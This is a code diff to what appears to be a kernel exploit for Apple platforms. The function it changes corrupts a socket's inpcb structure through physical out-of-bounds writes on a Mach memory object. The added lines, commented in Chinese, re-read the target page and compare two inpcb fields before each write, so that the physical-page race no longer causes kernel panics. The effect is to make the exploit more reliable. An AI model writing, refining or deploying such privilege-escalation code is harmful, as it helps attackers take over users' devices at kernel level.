@@ -231,6 +231,9 @@ kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_
     struct timespec cw_t0, cw_now;
     clock_gettime(CLOCK_MONOTONIC, &cw_t0);
     bool corrupted = false;
+    /* BUILD 36：写前复核用的缓冲（g_ctx.oob_size = 0xf00） */
+    static uint8_t verify_buffer[0x1000];
+
     for (int corrupt_try = 0; corrupt_try < 64; corrupt_try++) {
         clock_gettime(CLOCK_MONOTONIC, &cw_now);
         if ((cw_now.tv_sec - cw_t0.tv_sec) >= 8) {
@@ -240,6 +243,31 @@ kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_
         if ((corrupt_try % 8) == 0) {
             LOG_K("corrupt try %d/64", corrupt_try);
         }
+
+        /*
+         * BUILD 36：写前复核。
+         * 这个漏洞是物理页竞态：读到的页和写回的页可能已经不是同一张。
+         * 直接写 0xf00 字节到随机物理页 = 内核随机损坏 = panic/重启。
+         * 这里在写之前再读一次同一 offset，比对目标 inpcb 的两个稳定字段
+         * （inp_list.le_prev 与 icmp6filt）；不一致就跳过这次写，只损失一次机会。
+         */
+        if (physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size,
+                                            g_ctx.oob_offset, verify_buffer) != KERN_SUCCESS) {
+            LOG_ERR("corrupt: 第 %d 次写前复核读取失败，放弃本页", corrupt_try);
+            break;
+        }
+        {
+            uint64_t prev_before = 0, prev_now = 0, filt_before = 0, filt_now = 0;
+            memcpy(&prev_before, read_buffer + pcb_start_offset + 0x28, 8);
+            memcpy(&prev_now, verify_buffer + pcb_start_offset + 0x28, 8);
+            memcpy(&filt_before, read_buffer + pcb_start_offset + offsets.inpcb_icmp6filt, 8);
+            memcpy(&filt_now, verify_buffer + pcb_start_offset + offsets.inpcb_icmp6filt, 8);
+            if (prev_before != prev_now || filt_before != filt_now) {
+                LOG_K("corrupt: 第 %d 次写前复核不一致（页已漂移），跳过本次写", corrupt_try);
+                continue;
+            }
+        }
+
         // write
         if (physical_oob_write_mo(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, write_buffer) != KERN_SUCCESS) {
             LOG_ERR("corrupt: 第 %d 次写失败，放弃本页", corrupt_try);
